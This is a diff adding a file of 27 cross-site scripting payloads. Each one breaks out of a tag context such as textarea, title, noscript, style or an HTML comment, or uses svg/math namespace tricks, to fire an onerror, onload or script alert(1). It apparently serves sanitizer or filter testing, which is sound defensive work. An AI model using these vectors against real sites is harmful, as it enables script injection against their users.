@@ -1,0 +1,27 @@
+</textarea><svg onload=alert(1)>
+</textarea><img src=x onerror=alert(1)>
+</title><svg onload=alert(1)>
+</xmp><img src=x onerror=alert(1)>
+</noscript><img src=x onerror=alert(1)>
+</noembed><script>alert(1)</script>
+</noframes><svg onload=alert(1)>
+</plaintext><script>alert(1)</script>
+</iframe><script>alert(1)</script>
+</style><img src=x onerror=alert(1)>
+--><script>alert(1)</script><!--
+--!><svg onload=alert(1)>
+--><img src=x onerror=alert(1)>
+<!--><img src=x onerror=alert(1)>
+<!--><svg onload=alert(1)-->
+<svg></p><style><a id="</style><img src=1 onerror=alert(1)>">
+<math><foo style>a<foo bar="&lt;/style&gt;&lt;img src=x onerror=alert(1)&gt;">
+<img src=x alt="</xmp><img src=x onerror=alert(1)>">
+<textarea><p title="</textarea><img src=x onerror=alert(1)>">
+<iframe><p title="</iframe><img src=x onerror=alert(1)>">
+<noembed><p title="</noembed><img src=x onerror=alert(1)>">
+<noscript><a alt="</noscript><img src onerror=alert(1)">">Hello</a></noscript>
+<div id="</textarea><img src=x onerror=alert(1)>"></div>
+<style><img src=x onerror=alert(1)></style>
+<svg><foreignObject><img src=x onerror=alert(1)></foreignObject></svg>
+<xmp><img src=x onerror=alert(1)></xmp>
+<svg><p title="</title><img src=x onerror=alert(1)>"></svg>
